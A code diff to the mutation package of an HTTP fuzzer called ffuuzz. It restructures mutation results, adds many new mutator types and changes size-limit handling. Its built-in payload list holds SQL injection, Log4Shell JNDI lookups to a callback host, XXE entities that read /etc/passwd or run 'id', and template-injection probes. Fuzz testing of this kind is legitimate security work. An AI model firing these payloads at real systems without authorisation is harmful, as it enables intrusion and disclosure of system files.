@@ -3,11 +3,13 @@
 package mutate
 
 import (
-	"encoding/base64"
+	"math"
 	"math/rand"
+	"slices"
 	"strings"
 
 	"ffuuzz/internal/model"
+	"ffuuzz/internal/stateful"
 )
 
 // fuzzStrings are common security-relevant payloads used by multiple mutators
@@ -62,9 +64,10 @@ var fuzzStrings = []string{
 	"');WAITFOR DELAY '0:0:10'--",
 
 	// --- LDAP / Log4Shell ---
-	"${jndi:ldap://evil.com/a}",
-	"${jndi:rmi://evil.com/a}",
-	"${jndi:dns://evil.com/a}",
+	// Reserved names keep default probes away from third-party callback services.
+	"${jndi:ldap://callback.ffuuzz.invalid/a}",
+	"${jndi:rmi://callback.ffuuzz.invalid/a}",
+	"${jndi:dns://callback.ffuuzz.invalid/a}",
 
 	// --- Template injection (SSTI) ---
 	"{{7*7}}",    // Jinja2/Mustache/Handlebars
@@ -90,7 +93,7 @@ var fuzzStrings = []string{
 
 	// --- XXE (XML External Entity) ---
 	`<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>`,
-	`<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://evil.com/xxe.dtd"> %xxe;]>`,
+	`<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://callback.ffuuzz.invalid/xxe.dtd"> %xxe;]>`,
 	`<!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]><foo>&xxe;</foo>`,
 
 	// --- SSRF (Server-Side Request Forgery) ---
@@ -143,20 +146,42 @@ var fuzzStrings = []string{
 }
 
 // MutationResult holds the output of a mutation operation.
+// Return by value; its evidence outlives scratch buffers and must never be pooled.
 type MutationResult struct {
 	Exchange  model.Exchange
 	Operators []string // names of applied mutation operators for reproducibility
-	Seed      int64    // RNG seed used
+	Status    MutationStatus
+	Reason    string
+	Changes   []MutationChange
 }
+
+type MutationStatus string
+
+const (
+	MutationApplied         MutationStatus = "applied"
+	MutationSkipped         MutationStatus = "skipped"
+	MutationNoOp            MutationStatus = "no_op"
+	MutationGenerationError MutationStatus = "generation_error"
+)
+
+// MutationChange is shared with the artifact model for lossless persistence.
+type MutationChange = model.MutationChange
 
 // SequenceMutationResult holds the output of a sequence mutation.
 type SequenceMutationResult struct {
-	Exchanges []model.Exchange
-	Operators []string
-	Seed      int64
+	Exploration         *stateful.Probe
+	ExplorationSelected bool
+	Sequence            *model.SequenceCriterion
+	Exchanges           []model.Exchange
+	Operators           []string
+	Status              MutationStatus
+	Reason              string
+	Changes             []MutationChange
 }
 
 // ExchangeMutator mutates a single Exchange.
+// Applied results include operators and exact changes; other results retain the
+// input and a reason. Callers never need to complete missing mutation evidence.
 type ExchangeMutator interface {
 	Mutate(ex model.Exchange, rng *rand.Rand, intensity float64) MutationResult
 }
@@ -173,50 +198,41 @@ func (f ExchangeMutatorFunc) Mutate(ex model.Exchange, rng *rand.Rand, intensity
 	return f(ex, rng, intensity)
 }
 
-// Config controls which mutation classes are enabled and their parameters.
-// EnabledOps controls per-category operator selection. If a category's slice is
-// nil or empty, all operators in that category are enabled.
-type Config struct {
-	PathQuery           bool
-	Headers             bool
-	JSONBody            bool
-	Params              bool
-	Sequence            bool
-	Intensity           float64
-	MaxURLLen           int
-	MaxHdrLen           int
-	MaxBodyLen          int
-	UserDictionary      *Dictionary // header dictionary (nil = built-in only)
-	UserDictionaryPaths []string    // paths to dictionary files to load
-
-	// Per-category operator filters.
-	URIEnabledOps       []string
-	HeaderEnabledOps    []string
-	JSONEnabledOps      []string
-	ParamEnabledOps     []string
-	PrimitiveEnabledOps []string
-	SequenceEnabledOps  []string
+// PipelineResources contains prepared runtime inputs, never API-provided file paths.
+type PipelineResources struct {
+	Dictionary *Dictionary
 }
 
 // DefaultConfig returns sensible defaults for mutation configuration.
-func DefaultConfig() Config {
-	return Config{
+func DefaultConfig() model.MutationConfig {
+	return model.MutationConfig{
 		PathQuery:  true,
 		Headers:    true,
 		JSONBody:   true,
 		Params:     true,
 		Sequence:   true,
 		Intensity:  0.5,
-		MaxURLLen:  8192,
-		MaxHdrLen:  8192,
-		MaxBodyLen: 1 << 20, // 1MB
+		MaxURLLen:  model.DefaultHTTPURLBytes,
+		MaxHdrLen:  model.DefaultHTTPHeaderBytes,
+		MaxBodyLen: model.DefaultHTTPBodyBytes,
 	}
 }
 
 // Pipeline composes multiple ExchangeMutators into a single mutator that applies
 // enabled mutation classes in sequence based on the config.
 type Pipeline struct {
-	cfg           Config
+	xmlM       *XMLMutator
+	multipartM *MultipartMutator
+	graphqlM   *GraphQLMutator
+	authM      *AuthMutator
+	corsM      *CORSMutator
+	encodingM  *EncodingMutator
+	grammarM   *GrammarAwareStringMutator
+
+	schemaM       *SchemaAwareMutator
+	llmM          *LLMMutator
+	cfg           model.MutationConfig
+	limits        model.HTTPRequestLimits
 	primitive     *PrimitiveMutator
 	uri           *URIMutator
 	header        *HeaderMutator
@@ -225,21 +241,38 @@ type Pipeline struct {
 	intensityFunc func(operatorPrefix string) float64 // optional: adaptive intensity
 }
 
-// NewPipeline creates a Pipeline from config.
-func NewPipeline(cfg Config) *Pipeline {
-	dict := cfg.UserDictionary
-	// Load dictionary files if configured and no explicit dictionary provided
-	if dict == nil && len(cfg.UserDictionaryPaths) > 0 {
-		d := LoadFromFiles(cfg.UserDictionaryPaths)
-		dict = d
+// NewPipeline uses canonical settings and separately prepared runtime resources.
+func NewPipeline(cfg model.MutationConfig, resources PipelineResources) *Pipeline {
+	// Every operator and the final guard receive the same resolved bounds.
+	limits := cfg.RequestLimits()
+	cfg.MaxURLLen, cfg.MaxHdrLen, cfg.MaxBodyLen = limits.MaxURLLen, limits.MaxHdrLen, limits.MaxBodyLen
+	dict := resources.Dictionary
+	if dict == nil {
+		dict = NewDictionary() // campaign corpus extraction needs a dictionary
+	}
+	// Default selection uses the same prerequisites exposed by the public catalog.
+	features := operatorFeatures{malformedHeaders: cfg.AllowMalformedHeaders, malformedJSON: cfg.AllowMalformedJSON,
+		malformedMultipart: cfg.AllowMalformedMultipart, malformedEncoding: cfg.AllowMalformedEncoding, customGrammar: cfg.GrammarBNF != ""}
+	ops := func(category string, configured []string) []string {
+		return selectedOperators(category, configured, features)
 	}
 	return &Pipeline{
+		xmlM:       &XMLMutator{MaxURLLen: limits.MaxURLLen, MaxHdrLen: limits.MaxHdrLen, MaxBodyLen: limits.MaxBodyLen, XXEURI: cfg.XMLXXEURI, EnabledOps: ops("xml", cfg.XML)},
+		multipartM: &MultipartMutator{MaxURLLen: limits.MaxURLLen, MaxHdrLen: limits.MaxHdrLen, MaxBodyLen: limits.MaxBodyLen, AllowMalformed: cfg.AllowMalformedMultipart, EnabledOps: ops("multipart", cfg.Multipart)},
+		graphqlM:   &GraphQLMutator{MaxURLLen: limits.MaxURLLen, MaxBodyLen: cfg.MaxBodyLen, MaxDepth: cfg.GraphQLMaxDepth, MaxAliases: cfg.GraphQLMaxAliases, MaxBatch: cfg.GraphQLMaxBatch, EnabledOps: ops("graphql", cfg.GraphQLOps)},
+		authM:      &AuthMutator{MaxURLLen: limits.MaxURLLen, MaxBodyLen: limits.MaxBodyLen, MaxHdrLen: limits.MaxHdrLen, HMACKey: []byte(cfg.AuthHMACKey), ConfusionKey: []byte(cfg.AuthConfusionKey), EnabledOps: ops("auth", cfg.AuthOps)},
+		corsM:      &CORSMutator{MaxURLLen: limits.MaxURLLen, MaxBodyLen: limits.MaxBodyLen, MaxHdrLen: limits.MaxHdrLen, EnabledOps: ops("cors", cfg.CORSOps)},
+		encodingM:  &EncodingMutator{MaxHdrLen: limits.MaxHdrLen, MaxBodyLen: limits.MaxBodyLen, MaxURLLen: limits.MaxURLLen, AllowMalformed: cfg.AllowMalformedEncoding, EnabledOps: ops("encoding", cfg.EncodingOps)},
+		grammarM:   prepareGrammarMutator(&GrammarAwareStringMutator{MaxBodyLen: cfg.MaxBodyLen, BNF: cfg.GrammarBNF, StartRule: cfg.GrammarStart, EnabledOps: ops("grammar", cfg.GrammarOps)}),
+		// Schema hints are consumed only when SchemaAware is explicitly enabled.
+		schemaM:   &SchemaAwareMutator{MaxURLLen: limits.MaxURLLen, MaxHdrLen: limits.MaxHdrLen, MaxBodyLen: limits.MaxBodyLen},
 		cfg:       cfg,
-		primitive: &PrimitiveMutator{EnabledOps: filterOperators(cfg.PrimitiveEnabledOps, allPrimitiveOps)},
-		uri:       &URIMutator{MaxURLLen: cfg.MaxURLLen, EnabledOps: filterOperators(cfg.URIEnabledOps, allURIOps)},
-		header:    &HeaderMutator{MaxHdrLen: cfg.MaxHdrLen, UserDict: dict, EnabledOps: filterOperators(cfg.HeaderEnabledOps, allHeaderOps)},
-		jsonM:     &JSONMutator{MaxBodyLen: cfg.MaxBodyLen, EnabledOps: filterOperators(cfg.JSONEnabledOps, allJSONOps)},
-		param:     &ParamMutator{EnabledOps: filterOperators(cfg.ParamEnabledOps, allParamOps)},
+		limits:    limits,
+		primitive: &PrimitiveMutator{MaxURLLen: limits.MaxURLLen, MaxHdrLen: limits.MaxHdrLen, MaxBodyLen: limits.MaxBodyLen, EnabledOps: ops("primitive", cfg.Primitive)},
+		uri:       &URIMutator{MaxURLLen: cfg.MaxURLLen, AllowMalformed: cfg.AllowMalformedURI, EnabledOps: ops("uri", cfg.URI)},
+		header:    &HeaderMutator{MaxURLLen: limits.MaxURLLen, MaxBodyLen: limits.MaxBodyLen, MaxHdrLen: limits.MaxHdrLen, UserDict: dict, AllowMalformed: cfg.AllowMalformedHeaders, EnabledOps: ops("header", cfg.Header)},
+		jsonM:     &JSONMutator{MaxBodyLen: cfg.MaxBodyLen, AllowMalformed: cfg.AllowMalformedJSON, EnabledOps: ops("json", cfg.JSON)},
+		param:     &ParamMutator{MaxHdrLen: limits.MaxHdrLen, MaxURLLen: limits.MaxURLLen, MaxBodyLen: limits.MaxBodyLen, EnabledOps: ops("param", cfg.Param)},
 	}
 }
 
@@ -248,18 +281,10 @@ var (
 	allURIOps       = []string{"path_segment", "query_param", "reserved_inject", "percent_encoding", "slash_manipulation", "long_value"}
 	allHeaderOps    = []string{"add", "remove", "duplicate", "long_value", "dict_substitute", "conflicting"}
 	allJSONOps      = []string{"type_substitute", "object_key", "array_mutation", "boundary_values", "depth_stress", "string_mutation"}
-	allParamOps     = []string{"string_mutation"}
+	allParamOps     = []string{"string_mutation", "add", "duplicate", "remove"}
 	allPrimitiveOps = []string{"bitflip", "byteflip", "arith", "interesting", "block_op", "splice"}
+	allSchemaOps    = []string{"integer_boundary", "number_boundary", "boolean_boundary", "email_injection", "string_max_boundary", "string_min_boundary", "string_injection", "enum_boundary", "type_boundary"}
 )
-
-// AllSeqOps is the exported list of all sequence operator names (without "seq:" prefix).
-var AllSeqOps = []string{"drop", "duplicate", "swap", "perstep"}
-
-// FilterOperators is the exported version of filterOperators for use by callers
-// outside the mutate package (e.g. engine).
-func FilterOperators(enabled []string, allOps []string) []string {
-	return filterOperators(enabled, allOps)
-}
 
 // resolveOps returns the effective operator list for a mutator.
 // nil means all operators are enabled (default behavior).
@@ -269,29 +294,6 @@ func resolveOps(configured []string, all []string) []string {
 		return all
 	}
 	return configured
-}
-
-// filterOperators returns the subset of allOps that are listed in enabled.
-// If enabled is nil or empty, returns allOps (backward compatible: all enabled).
-// If none of the enabled names match any known operator, falls back to allOps.
-func filterOperators(enabled []string, allOps []string) []string {
-	if len(enabled) == 0 {
-		return allOps
-	}
-	allowed := make(map[string]bool, len(enabled))
-	for _, op := range enabled {
-		allowed[op] = true
-	}
-	result := make([]string, 0, len(enabled))
-	for _, op := range allOps {
-		if allowed[op] {
-			result = append(result, op)
-		}
-	}
-	if len(result) == 0 {
-		return allOps
-	}
-	return result
 }
 
 // Intensity returns the configured mutation intensity.
@@ -311,120 +313,112 @@ func (p *Pipeline) SetIntensityCallback(fn func(operatorPrefix string) float64) 
 	p.intensityFunc = fn
 }
 
+// SetLLMPlan installs a frozen cache before any worker uses this pipeline.
+func (p *Pipeline) SetLLMPlan(plan *LLMMutator) { p.llmM = plan }
+
 // Mutate applies enabled mutation operators to an exchange.
 func (p *Pipeline) Mutate(ex model.Exchange, rng *rand.Rand, intensity float64) MutationResult {
-	var ops []string
+	if rng == nil || intensity <= 0 || math.IsNaN(intensity) {
+		return mutationOutcome(ex, MutationSkipped, "disabled_or_missing_rng")
+	}
+	if intensity > 1 {
+		intensity = 1
+	}
+	type candidate struct {
+		enabled bool
+		prefix  string
+		mutator ExchangeMutator
+	}
+	candidates := []candidate{
+		{p.cfg.SchemaAware && len(ex.Request.SchemaHints) > 0, "schema", p.schemaM},
+		{p.cfg.XMLBody, "xml", p.xmlM}, {p.cfg.MultipartBody, "multipart", p.multipartM},
+		{p.cfg.GraphQL, "graphql", p.graphqlM}, {p.cfg.Grammar, "grammar", p.grammarM},
+		{p.cfg.JSONBody, "json", p.jsonM}, {p.cfg.PathQuery, "uri", p.uri},
+		{p.cfg.Headers, "header", p.header}, {p.cfg.Params, "param", p.param},
+		{p.cfg.Auth, "auth", p.authM}, {p.cfg.CORS, "cors", p.corsM},
+		{p.cfg.Encoding, "encoding", p.encodingM}, {p.cfg.PrimitiveBody, "primitive", p.primitive},
+	}
+	// Keep the disabled pipeline's RNG sequence and legacy behavior unchanged.
+	if p.llmM != nil {
+		candidates = append(candidates, candidate{true, "llm", p.llmM})
+		// A frozen LLM plan matches the original seed, before combined URI/auth edits.
+		if p.cfg.CombineMutations {
+			llm := candidates[len(candidates)-1]
+			copy(candidates[1:], candidates[:len(candidates)-1])
+			candidates[0] = llm
+		}
+	}
+	// A single successful operation is the default. Random order prevents one
+	// applicable category from starving every category that follows it.
+	if !p.cfg.CombineMutations {
+		rng.Shuffle(len(candidates), func(i, j int) { candidates[i], candidates[j] = candidates[j], candidates[i] })
+	}
+	// Mutators own their output; reading the seed needs no speculative deep copy.
 	result := ex
-
-	uriMult, hdrMult, jsonMult, paramMult := 1.0, 1.0, 1.0, 1.0
-	if p.intensityFunc != nil {
-		uriMult = p.intensityFunc("uri")
-		hdrMult = p.intensityFunc("header")
-		jsonMult = p.intensityFunc("json")
-		paramMult = p.intensityFunc("param")
-	}
-
-	if p.cfg.PathQuery && rng.Float64() < intensity*uriMult {
-		r := p.uri.Mutate(result, rng, intensity)
+	var operators []string
+	var changes []MutationChange
+	status, reason := MutationSkipped, "no_mutation_selected"
+	bodyChanged := false
+	for _, c := range candidates {
+		if !c.enabled {
+			continue
+		}
+		// Structured body mutations may combine with headers/URI, but never with
+		// another body rewrite which would erase evidence for the first operation.
+		bodyCategory := c.prefix == "llm" || c.prefix == "schema" || c.prefix == "xml" || c.prefix == "multipart" || c.prefix == "graphql" || c.prefix == "grammar" || c.prefix == "json" || c.prefix == "param" || c.prefix == "encoding" || c.prefix == "primitive"
+		if bodyChanged && bodyCategory {
+			continue
+		}
+		multiplier := 1.0
+		if p.intensityFunc != nil {
+			multiplier = p.intensityFunc(c.prefix)
+		}
+		if math.IsNaN(multiplier) || multiplier <= 0 || rng.Float64() >= intensity*multiplier {
+			continue
+		}
+		r := c.mutator.Mutate(result, rng, intensity)
+		if r.Status != MutationApplied {
+			if status != MutationGenerationError {
+				status, reason = r.Status, r.Reason
+			}
+			continue
+		}
+		// Validate limits without cloning and truncating a throwaway exchange.
+		if !p.withinSizeLimits(r.Exchange) {
+			status, reason = MutationSkipped, "pipeline_budget_exceeded"
+			continue
+		}
+		if r.Exchange.Request.BodyB64 != result.Request.BodyB64 {
+			bodyChanged = true
+		}
 		result = r.Exchange
-		ops = append(ops, r.Operators...)
+		operators = append(operators, r.Operators...)
+		changes = append(changes, r.Changes...)
+		if !p.cfg.CombineMutations || result.Request.HTTP1Framing != "" {
+			break
+		}
 	}
-
-	if p.cfg.Headers && rng.Float64() < intensity*hdrMult {
-		r := p.header.Mutate(result, rng, intensity)
-		result = r.Exchange
-		ops = append(ops, r.Operators...)
+	if len(operators) == 0 {
+		return mutationOutcome(ex, status, reason)
 	}
-
-	if p.cfg.JSONBody && rng.Float64() < intensity*jsonMult {
-		r := p.jsonM.Mutate(result, rng, intensity)
-		result = r.Exchange
-		ops = append(ops, r.Operators...)
-	}
-
-	if p.cfg.Params && rng.Float64() < intensity*paramMult {
-		r := p.param.Mutate(result, rng, intensity)
-		result = r.Exchange
-		ops = append(ops, r.Operators...)
-	}
-
-	// If nothing was applied, at least apply a primitive mutation to the body
-	if len(ops) == 0 {
-		r := p.primitive.Mutate(result, rng, intensity)
-		result = r.Exchange
-		ops = append(ops, r.Operators...)
-	}
-
-	// Post-mutation size guards
-	result = p.enforceSizeLimits(result)
-
-	return MutationResult{Exchange: result, Operators: ops}
+	return MutationResult{Exchange: result, Operators: operators, Changes: changes, Status: MutationApplied}
 }
 
-// enforceSizeLimits truncates URL, headers, and body that exceed configured maximums.
-func (p *Pipeline) enforceSizeLimits(ex model.Exchange) model.Exchange {
-	maxURL := p.cfg.MaxURLLen
-	if maxURL <= 0 {
-		maxURL = 8192
-	}
-	maxHdr := p.cfg.MaxHdrLen
-	if maxHdr <= 0 {
-		maxHdr = 8192
-	}
-	maxBody := p.cfg.MaxBodyLen
-	if maxBody <= 0 {
-		maxBody = 1 << 20
-	}
-
-	// Truncate path+query combined length
-	combined := ex.Request.Path
-	if ex.Request.Query != "" {
-		combined += "?" + ex.Request.Query
-	}
-	if len(combined) > maxURL {
-		if len(ex.Request.Path) > maxURL {
-			ex.Request.Path = ex.Request.Path[:maxURL]
-			ex.Request.Query = ""
-		} else {
-			remaining := maxURL - len(ex.Request.Path) - 1 // -1 for "?"
-			if remaining > 0 && len(ex.Request.Query) > remaining {
-				ex.Request.Query = ex.Request.Query[:remaining]
-			} else if remaining <= 0 {
-				ex.Request.Query = ""
-			}
-		}
-	}
-
-	// Truncate header values
-	for k, vals := range ex.Request.Headers {
-		for i, v := range vals {
-			if len(v) > maxHdr {
-				vals[i] = v[:maxHdr]
-			}
-		}
-		ex.Request.Headers[k] = vals
-	}
-
-	// Truncate body (base64-encoded)
-	if ex.Request.BodyB64 != "" {
-		bodyBytes, err := base64.StdEncoding.DecodeString(ex.Request.BodyB64)
-		if err == nil && len(bodyBytes) > maxBody {
-			bodyBytes = bodyBytes[:maxBody]
-			ex.Request.BodyB64 = base64.StdEncoding.EncodeToString(bodyBytes)
-			ex.Request.BodyTruncated = true
-		}
-	}
-
-	return ex
+// Oversized candidates are rejected intact; validation never rewrites evidence.
+func (p *Pipeline) withinSizeLimits(ex model.Exchange) bool {
+	return mutationBudgetReason(ex, p.limits.MaxURLLen, p.limits.MaxHdrLen, p.limits.MaxBodyLen) == ""
 }
 
-// mapKeys returns the keys of a map[string][]string (e.g. http.Header, url.Values).
-func mapKeys(m map[string][]string) []string {
+// RequestLimits returns the immutable generation policy for replay wiring.
+func (p *Pipeline) RequestLimits() model.HTTPRequestLimits { return p.limits }
+
+// mapKeys keeps map traversal deterministic for seeded mutations.
+func mapKeys[V any](m map[string]V) []string {
+	// Mutation hot paths know the size and avoid growing an intermediate slice.
 	keys := make([]string, 0, len(m))
-	for k := range m {
-		keys = append(keys, k)
+	for key := range m {
+		keys = append(keys, key)
 	}
+	slices.Sort(keys)
 	return keys
 }
-
-// enforceSizeLimits applies configured maximum lengths to the mutated exchange
